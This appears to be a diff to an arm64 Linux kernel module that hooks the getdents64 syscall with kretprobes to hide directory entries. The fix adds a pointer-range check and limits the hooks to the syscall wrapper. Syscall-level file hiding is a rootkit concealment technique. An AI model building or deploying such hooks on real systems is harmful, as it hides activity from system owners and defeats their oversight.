@@ -158,7 +158,13 @@ static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 	struct pt_regs *uregs;
 	uregs = (struct pt_regs *)regs->regs[0];
 	g_wind_hide_entry++;
-	if (!uregs)
+	/*
+	 * 只有 __arm64_sys_getdents64 这种 syscall wrapper 的 x0 才是
+	 * pt_regs 指针；ksys_getdents64 / __se_sys_getdents64 的 x0 是
+	 * fd 一个很小的整数，当指针解引用会直接 oops。
+	 * 既然后面只挂 wrapper，这里再加一道高半区校验兜底。
+	 */
+	if ((unsigned long)uregs < 0xffff000000000000ULL)
 		return 0;
 	a->buf = (void __user *)uregs->regs[1];
 	a->count = (unsigned int)uregs->regs[2];
@@ -248,8 +254,8 @@ static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 }
 static const char *const hide_gd_syms[HIDE_GD_MAX] = {
 	"__arm64_sys_getdents64",
-	"ksys_getdents64",
-	"__se_sys_getdents64",
+	NULL,
+	NULL,
 };
 static int hide_gd_install(void)
 {
@@ -259,6 +265,8 @@ static int hide_gd_install(void)
 	for (i = 0; i < HIDE_GD_MAX; i++) {
 		struct kretprobe *krp;
 		int ret;
+		if (!hide_gd_syms[i])
+			break;
 		if (hide_gd_n >= HIDE_GD_MAX)
 			break;
 		krp = &hide_gd_krp[hide_gd_n];
